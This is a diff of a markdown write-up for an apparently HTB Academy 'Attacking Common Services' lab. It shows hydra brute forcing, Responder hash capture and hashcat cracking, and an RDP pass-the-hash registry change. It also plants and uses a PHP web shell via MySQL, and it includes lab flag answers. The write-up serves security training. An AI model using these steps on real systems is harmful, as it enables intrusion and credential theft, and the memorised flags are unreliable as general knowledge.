@@ -63,7 +63,6 @@ unzip <downloaded zip>
 ```
 
 
-
 ### Attacking FTP
 
 > **Lab Question (Page 2)**: What port is the FTP service running on?
@@ -93,9 +92,6 @@ nmap -sC -sV -p 2121 <target-IP>
 *_Figure 2.1 — Lab execution and output verification (Page 2)_*
 
 
-
-### Lets do that
-
 #### Technical Methodology & Exploit Execution:
 
 get users.list
@@ -107,9 +103,6 @@ get passwords.list
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/attacking-common-services/p003_02.jpg)
 *_Figure 3.2 — Lab execution and output verification (Page 3)_*
 
-
-
-### we will use 'hydra', using the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -127,9 +120,6 @@ The bruteforce found the credentials 'robin:7iz4rnckjsduza7'
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/attacking-common-services/p004_02.jpg)
 *_Figure 4.2 — Lab execution and output verification (Page 4)_*
 
-
-
-### to the target machine
 
 > **Lab Question (Page 5)**: Use the discovered username with its password to login via SSH and obtain the flag.txt file. Submit the contents as your answer.
 >
@@ -158,7 +148,6 @@ Then we will find the flag in the present working directory:
 
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/attacking-common-services/p005_03.jpg)
 *_Figure 5.3 — Lab execution and output verification (Page 5)_*
-
 
 
 ### Attacking SMB
@@ -195,7 +184,6 @@ Method 2: We can also use smbmap
 *_Figure 6.3 — Lab execution and output verification (Page 6)_*
 
 
-
 ### Metasploit
 
 > **Lab Question (Page 7)**: What is the password for the username "jason"?
@@ -229,9 +217,6 @@ run
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/attacking-common-services/p007_01.png)
 *_Figure 7.1 — Lab execution and output verification (Page 7)_*
 
-
-
-### failure
 
 > **Lab Question (Page 8)**: Login as the user "jason" via SSH and find the flag.txt file. Submit the contents as your answer.
 >
@@ -270,9 +255,6 @@ ssh -i id_rsa jason@<target-IP>
 *_Figure 8.2 — Lab execution and output verification (Page 8)_*
 
 
-
-### lets obtain the flag
-
 we are in.
 lets obtain the flag:
 
@@ -281,7 +263,6 @@ lets obtain the flag:
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/attacking-common-services/p009_02.jpg)
 *_Figure 9.2 — Lab execution and output verification (Page 9)_*
-
 
 
 ### Attacking SQL Databases
@@ -312,13 +293,9 @@ then enter the password:
 *_Figure 10.2 — Lab execution and output verification (Page 10)_*
 
 
-
-### them will result with 'access denied'
-
 We are in. lets see what non-default databases we are dealing with here:
 SELECT name FROM sys.databases WHERE name NOT IN ('master',
 'tempdb', 'model', 'msdb', 'resource');
-
 
 
 There are 2 databses – 'hmaildb' and 'flagDB', attempting to open either of
@@ -361,9 +338,6 @@ On the responder – we will capture the NTLMv2 hash of 'mssqlsvc':
 *_Figure 12.3 — Lab execution and output verification (Page 12)_*
 
 
-
-### hash using hashcat
-
 We obtained NTLMv2 hash, we will put that in a file called 'hash.txt':
 ```bash
 echo 'mssqlsvc::WIN-02-4c....00' > hash.txt
@@ -389,9 +363,6 @@ where -m 5600 is for NTLMv2 hash:
 ![Figure 13.3 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/attacking-common-services/p013_03.jpg)
 *_Figure 13.3 — Lab execution and output verification (Page 13)_*
 
-
-
-### same way we did with 'htbdbuser'
 
 > **Lab Question (Page 14)**: Enumerate the "flagDB" database and submit a flag as your answer.
 >
@@ -429,9 +400,6 @@ USE flagDB;
 *_Figure 14.2 — Lab execution and output verification (Page 14)_*
 
 
-
-### Lets see what tables we have on that database
-
 Access granted.
 Lets see what tables we have on that database:
 SELECT TABLE_NAME FROM INFORMATION_SCHEMA.TABLES WHERE
@@ -450,7 +418,6 @@ select * from tb_flag;
 
 ![Figure 15.3 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/attacking-common-services/p015_03.jpg)
 *_Figure 15.3 — Lab execution and output verification (Page 15)_*
-
 
 
 ### Attacking RDP
@@ -483,9 +450,6 @@ under HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\Lsa.'
 *_Figure 16.1 — Lab execution and output verification (Page 16)_*
 
 
-
-### The full message in the file is this
-
 > **Lab Question (Page 17)**: Connect via RDP with the Administrator account and submit the flag.txt as you answer.
 >
 > **Flag / Answer**: `HTB{RDP_P4$$_Th3_H4$#}`
@@ -513,7 +477,6 @@ reg add HKLM\System\CurrentControlSet\Control\Lsa /t
 REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f
 
 
-
 Now we exit the 'htb-rdp' RDP session, and RDP login with the administrator
 hash, using the xfreerdp command:
 ```bash
@@ -528,9 +491,6 @@ xfreerdp /v:<target-IP> /u:Administrator
 *_Figure 17.2 — Lab execution and output verification (Page 17)_*
 
 
-
-### Here is the flag
-
 Here is the flag:
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/attacking-common-services/p018_01.jpg)
@@ -538,7 +498,6 @@ Here is the flag:
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/attacking-common-services/p018_02.jpg)
 *_Figure 18.2 — Lab execution and output verification (Page 18)_*
-
 
 
 ### Attacking DNS
@@ -575,16 +534,12 @@ a single answer – 'ns.inlanefreight.htb'. that's our nameserver:
 *_Figure 19.2 — Lab execution and output verification (Page 19)_*
 
 
-
-### and in it
-
 Now, we need to link the nameserver to the target IP in '/etc/hosts':
 ```bash
 sudo nano /etc/hosts
 ```
 and in it:
 `<target-IP>` ns1.inlanefreight.htb
-
 
 
 Back to 'subbrute' folder:
@@ -616,7 +571,6 @@ dig axfr @<target-IP> hr.inlanefreight.htb
 *_Figure 21.1 — Lab execution and output verification (Page 21)_*
 
 
-
 ### Attacking Email Services
 
 > **Lab Question (Page 22)**: What is the available username for the domain inlanefreight.htb in the SMTP server?
@@ -636,9 +590,6 @@ smtp-user-enum -M RCPT -U users.list -D inlanefreight.htb -t
 ![Figure 22.1 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/attacking-common-services/p022_01.jpg)
 *_Figure 22.1 — Lab execution and output verification (Page 22)_*
 
-
-
-### Pop3 CLI is opened, lets login
 
 > **Lab Question (Page 23)**: Access the email account using the user credentials that you discovered and submit the flag in the email as your answer.
 >
@@ -672,9 +623,6 @@ PASS poohbear
 *_Figure 23.2 — Lab execution and output verification (Page 23)_*
 
 
-
-### 1 message, lets open it
-
 Mailbox is locked and ready, we are in. lets list the mails:
 LIST
 
@@ -697,7 +645,6 @@ RETR 1
 
 ![Figure 24.4 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/attacking-common-services/p024_04.jpg)
 *_Figure 24.4 — Lab execution and output verification (Page 24)_*
-
 
 
 ### Capstone: Skills Assessment
@@ -727,9 +674,6 @@ smtp-user-enum -M RCPT -U users.list -D inlanefreight.htb -t
 *_Figure 25.2 — Lab execution and output verification (Page 25)_*
 
 
-
-### with hydra, using rockyou.txt wordlist
-
 We found the username 'fiona',or more precisely – 'fiona@inlanefreight.htb' as
 valid username. Lets get her password, we will bruteforce the smtp service
 with hydra, using rockyou.txt wordlist:
@@ -754,9 +698,6 @@ And we will be required to enter credentials:
 *_Figure 26.2 — Lab execution and output verification (Page 26)_*
 
 
-
-### download them and open them in the pwnbox
-
 We will enter the obtained fiona credentials: 'fiona:987654321', and go in
 
 It seems to got to some file server, with 2 files available for download. Lets
@@ -780,9 +721,6 @@ Lets take a look in the http website:
 *_Figure 27.3 — Lab execution and output verification (Page 27)_*
 
 
-
-### login with the command
-
 #### Technical Methodology & Exploit Execution:
 
 `mysql -h <target-IP> -P 3306 -u fiona -p`
@@ -800,9 +738,6 @@ Naming it 'backdoor.php'
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/attacking-common-services/p028_02.jpg)
 *_Figure 28.2 — Lab execution and output verification (Page 28)_*
 
-
-
-### Lets have a small test of running 'whoami'
 
 The file is uploaded.
 Lets have a small test of running 'whoami':
@@ -834,14 +769,10 @@ C:\Users\Administrator\Desktop
 *_Figure 29.4 — Lab execution and output verification (Page 29)_*
 
 
-
-### Now we can get the flag, using 'type' command
-
 #### Technical Methodology & Exploit Execution:
 
 `http://<target-IP>/backdoor.php?cmd=type%20C:\Users\Administrator\Desktop\f`
 lag.txt
-
 
 
 We can also get the file from the mysql CLI, using 'LOAD_FILE' function (in
@@ -857,7 +788,6 @@ select LOAD_FILE('C:/Users/Administrator/Desktop/flag.txt');
 
 ![Figure 30.2 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/attacking-common-services/p030_02.jpg)
 *_Figure 30.2 — Lab execution and output verification (Page 30)_*
-
 
 
 ### Attacking Common Services - Medium
@@ -891,9 +821,6 @@ It seems we are dealing with ftp port.
 *_Figure 31.2 — Lab execution and output verification (Page 31)_*
 
 
-
-### Lets conduct further scans on it
-
 Lets conduct further scans on it:
 ```bash
 nmap <target-IP> -p 30021 -sV -sC
@@ -914,9 +841,6 @@ There is a directory called 'simon'.
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/attacking-common-services/p032_02.jpg)
 *_Figure 32.2 — Lab execution and output verification (Page 32)_*
 
-
-
-### Lets enter it, see what's inside and get it
 
 Lets enter it, see what's inside and get it:
 
@@ -942,9 +866,6 @@ We found a password – the credentials are 'simon:8Ns8j1b!23hs4921smHzwn'
 *_Figure 33.3 — Lab execution and output verification (Page 33)_*
 
 
-
-### then enter the password
-
 Lets ssh login to the target machine using the obtained credentials:
 ```bash
 ssh simon@<target-IP>
@@ -958,7 +879,6 @@ We are in. lets see what's is in the home's directoy, and take the flag in it:
 
 ![Figure 34.2 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/attacking-common-services/p034_02.jpg)
 *_Figure 34.2 — Lab execution and output verification (Page 34)_*
-
 
 
 ### Attacking Common Services - Hard
@@ -998,9 +918,6 @@ set STOP_ON_SUCCESS true
 *_Figure 35.1 — Lab execution and output verification (Page 35)_*
 
 
-
-### Lets see what shares simon can access
-
 Credentials found: 'simon:liverpool'
 
 Lets see what shares simon can access:
@@ -1028,9 +945,6 @@ smbclient -U simon \\\\<target-IP>\\home
 ![Figure 36.3 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/attacking-common-services/p036_03.jpg)
 *_Figure 36.3 — Lab execution and output verification (Page 36)_*
 
-
-
-### interface
 
 There are numerous directories to search, it might be tedious with the smb CLI.
 
@@ -1063,9 +977,6 @@ We can easily observe that Simon txt file is 'random.txt'.
 ![Figure 37.3 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/attacking-common-services/p037_03.jpg)
 *_Figure 37.3 — Lab execution and output verification (Page 37)_*
 
-
-
-### Lets check its content
 
 > **Lab Question (Page 38)**: Enumerate the target and find a password for the user Fiona. What is her password?
 >
@@ -1127,9 +1038,6 @@ In addition to simon – we can also impersonate john.
 *_Figure 39.2 — Lab execution and output verification (Page 39)_*
 
 
-
-### Lets use it and impersonate him
-
 > **Lab Question (Page 40)**: Submit the contents of the flag.txt file on the Administrator Desktop.
 >
 > **Flag / Answer**: `HTB{46u$!n9_l!nk3d_$3rv3r$}`
@@ -1140,7 +1048,6 @@ In addition to simon – we can also impersonate john.
 in the previous question we established we can impersonate john.
 Lets use it and impersonate him:
 EXECUTE AS LOGIN = 'john';
-
 
 
 Now, going back the txt files extracted from the SMB server, one of them was
@@ -1163,9 +1070,6 @@ SELECT srvname, isremote FROM sysservers
 ![Figure 40.3 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/attacking-common-services/p040_03.png)
 *_Figure 40.3 — Lab execution and output verification (Page 40)_*
 
-
-
-### We will run the sequence of mssql commands
 
 There are 2 servers, the value '0' for 'isremote' indicates linked local server.
 that would be 'LOCAL.TEST.LINKED.SRV'.
